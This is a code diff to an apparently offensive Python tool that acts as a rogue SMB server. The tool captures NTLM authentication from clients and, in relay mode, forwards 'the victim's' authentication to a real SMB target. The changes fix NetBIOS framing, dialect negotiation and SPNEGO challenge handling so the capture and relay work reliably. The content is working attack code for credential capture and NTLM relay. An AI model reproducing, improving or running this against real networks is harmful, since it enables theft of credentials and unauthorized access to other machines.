@@ -58,11 +58,16 @@ def smb2_negotiate_response(msgid, dialect=0x0202):
 
 
 def parse_negotiate_dialects(data):
-    """SMB2 NEGOTIATE request -> list of offered dialect u16s."""
-    if len(data) < 88:
+    """SMB2 NEGOTIATE request -> list of offered dialect u16s.
+    Dialect array sits at 64+28 for <=3.0.2 requests; only 3.1.1 requests
+    carry NegotiateContext* fields there (array then at 64+36). Sniff which
+    layout applies by checking whether u16@92 is a known dialect."""
+    if len(data) < 96:
         return []
     count = struct.unpack("<H", data[66:68])[0]
-    off = struct.unpack("<H", data[64 + 28:64 + 30])[0] or 72
+    known = (0x02FF, 0x0202, 0x0210, 0x0300, 0x0302, 0x0311)
+    off = 92 if (len(data) >= 94
+                 and struct.unpack("<H", data[92:94])[0] in known) else 100
     out = []
     for i in range(count):
         p = off + i * 2
@@ -113,13 +118,13 @@ def parse_session_setup(data):
 
 
 class NbssStream:
-    """NetBIOS framing over a socket stream. Port 139 clients use 0x00
-    (session-data) framing; direct-TCP clients on 445 use 0xFE. We echo back
-    whatever framing the client chose."""
+    """NetBIOS-style framing (4-byte header: type + 24-bit length).
+    Data frames on BOTH 139 and 445 use type 0x00 -- there is no 0xFE frame
+    type (0xFE is the SMB2 magic that follows the header). 139-only frames:
+    0x81 session request (answered), 0x85 keep-alive (ignored)."""
 
     def __init__(self, reader, writer):
         self.r, self.w = reader, writer
-        self.framing = 0x00                  # default until first data frame
 
     async def recv(self):
         raw = await self.r.readexactly(4)
@@ -130,24 +135,22 @@ class NbssStream:
             return await self.recv()
         if typ == 0x85:                      # keep-alive
             return 0x85, b""
-        if typ in (0x00, 0xFE):              # 139 = 0x00, 445 = 0xFE
-            self.framing = typ
-        return typ, await self.r.readexactly(ln) if ln else b""
+        return typ, (await self.r.readexactly(ln) if ln else b"")
 
     async def send(self, payload):
-        self.w.write(bytes([self.framing]) + len(payload).to_bytes(3, "big")
-                     + payload)
+        self.w.write(b"\x00" + len(payload).to_bytes(3, "big") + payload)
         await self.w.drain()
 
 
 class CaptureSink:
-    """Called with every captured Type3. Shared across connections."""
+    """Holds the precomputed SPNEGO Type2 and records captured Type3s."""
 
-    def __init__(self, challenge, outdir=".", target_info=None):
+    def __init__(self, challenge, outdir=".", type2=None):
         self.challenge = challenge
         self.outdir = outdir
         self.captures = []
-        self.ti = target_info or ("", "", "")
+        self.type2 = type2 or ntlm.spnego_negtokenresp(
+            ntlm.build_type2(challenge))
 
     async def record(self, d):
         self.captures.append(d)
@@ -181,15 +184,13 @@ class CaptureConnection:
         self.s, self.sink = stream, sink
 
     async def run(self):
-        d, h, f = self.sink.ti
-        type2 = ntlm.spnego_negtokenresp(ntlm.build_type2(
-            self.sink.challenge, domain=d, server=h, fqdn=f))
+        type2 = self.sink.type2          # precomputed (flags/AV per CLI)
         while True:
             try:
                 typ, data = await self.s.recv()
             except (asyncio.IncompleteReadError, ConnectionError):
                 return
-            if typ not in (0x00, 0xFE) or len(data) < 4:
+            if typ != 0x00 or len(data) < 4:
                 continue
             if data[:4] == b"\xffSMB":                    # SMB1 negotiate
                 if b"SMB 2.???" in data:
@@ -203,7 +204,7 @@ class CaptureConnection:
                 if pick is None:
                     print("[!] pure-SMB1 client, unsupported")
                     return
-                await self.s.send(smb1_dialect_switch(0xFFFF))
+                await self.s.send(smb1_dialect_switch(pick))
                 continue
             if data[:4] != b"\xfeSMB":
                 continue
@@ -230,15 +231,13 @@ class RelayConnection:
     """Relay mode: forward the victim's SMB2 auth to a real SMB target.
     We translate SMB1-negotiate clients via the dialect switch first."""
 
-    def __init__(self, victim_stream, target_reader, target_writer,
-                 target_framing=0xFE):
+    def __init__(self, victim_stream, target_reader, target_writer):
         self.v = victim_stream
         self.tr, self.tw = target_reader, target_writer
-        self.tf = target_framing             # 0xFE for direct-TCP (445)
 
     async def _t_send(self, payload):
-        self.tw.write(bytes([self.tf]) + len(payload).to_bytes(3, "big")
-                      + payload)
+        # direct-TCP (445) data frames use NBSS type 0x00
+        self.tw.write(b"\x00" + len(payload).to_bytes(3, "big") + payload)
         await self.tw.drain()
 
     async def _t_recv(self):
@@ -271,16 +270,17 @@ class RelayConnection:
                 typ, data = await self.v.recv()
             except (asyncio.IncompleteReadError, ConnectionError):
                 return
-            if typ not in (0x00, 0xFE) or len(data) < 4:
+            if typ != 0x00 or len(data) < 4:
                 continue
             if data[:4] == b"\xffSMB":
                 if b"SMB 2.???" in data:
                     await self.v.send(smb2_negotiate_response(0, 0x02ff))
                     continue
                 dias = parse_smb1_dialects(data)
-                if not any(n == b"SMB 2.002" for n, _ in dias):
+                pick = next((i for n, i in dias if n == b"SMB 2.002"), None)
+                if pick is None:
                     return
-                await self.v.send(smb1_dialect_switch(0xFFFF))
+                await self.v.send(smb1_dialect_switch(pick))
                 continue
             if data[:4] != b"\xfeSMB":
                 continue
